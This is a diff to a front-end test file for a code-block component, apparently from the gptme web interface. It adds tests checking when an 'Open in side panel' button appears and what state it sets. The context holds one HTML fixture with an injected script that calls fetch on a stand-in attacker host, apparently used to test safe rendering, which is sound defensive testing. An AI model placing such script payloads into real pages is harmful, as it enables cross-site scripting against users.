@@ -4,6 +4,8 @@ import { TabbedCodeBlock } from '../TabbedCodeBlock';
 import * as smd from '@/utils/smd';
 import { customRenderer } from '@/utils/markdownRenderer';
 import { processNestedCodeBlocks } from '@/utils/markdownUtils';
+import { attachToolBlockPanelOpener } from '@/utils/toolBlockPanel';
+import { rightSidebarActiveTab$, selectedToolBlock$ } from '@/stores/sidebar';
 
 const HTML = '<script>fetch("https://attacker.example/")</script><h1>Hi</h1>';
 
@@ -225,5 +227,63 @@ describe('TabbedCodeBlock preview height cap', () => {
 
     expect(frame()).toHaveClass('inline-preview-frame');
     expect(frame()).not.toHaveClass('min-h-[450px]');
+  });
+});
+
+describe('TabbedCodeBlock open in side panel (gptme/gptme#6581)', () => {
+  const mount = (ctx: { inlineToolBlocks?: boolean }, host = true) => {
+    const outer = document.createElement('div');
+    if (host) outer.setAttribute('data-tool-panel-host', '');
+    const root = document.createElement('div');
+    outer.appendChild(root);
+    document.body.appendChild(outer);
+    const detach = attachToolBlockPanelOpener(root, () => ({
+      conversationId: 'c1',
+      messageIndex: 3,
+      ...ctx,
+    }));
+    const utils = render(
+      <TabbedCodeBlock
+        language="markdown"
+        codeText={'# Report'}
+        code={document.createElement('code')}
+      />,
+      { container: root }
+    );
+    return { ...utils, cleanup: () => (detach(), outer.remove()) };
+  };
+
+  afterEach(() => selectedToolBlock$.set(null));
+
+  it('opens the block in the panel with its source and message', () => {
+    const { cleanup } = mount({});
+    fireEvent.click(screen.getByRole('button', { name: 'Open in side panel' }));
+
+    expect(selectedToolBlock$.get()).toEqual({
+      conversationId: 'c1',
+      messageIndex: 3,
+      blockIndex: -1,
+      lang: 'markdown',
+      text: '# Report',
+    });
+    expect(rightSidebarActiveTab$.get()).toBe('step');
+    cleanup();
+  });
+
+  it('has no button where the message already lives in the panel', () => {
+    const { cleanup } = mount({ inlineToolBlocks: true });
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
+    cleanup();
+  });
+
+  it('has no button outside a layout that hosts the panel', () => {
+    const { cleanup } = mount({}, false);
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
+    cleanup();
+  });
+
+  it('has no button outside a chat message', () => {
+    render(block(HTML));
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
   });
 });
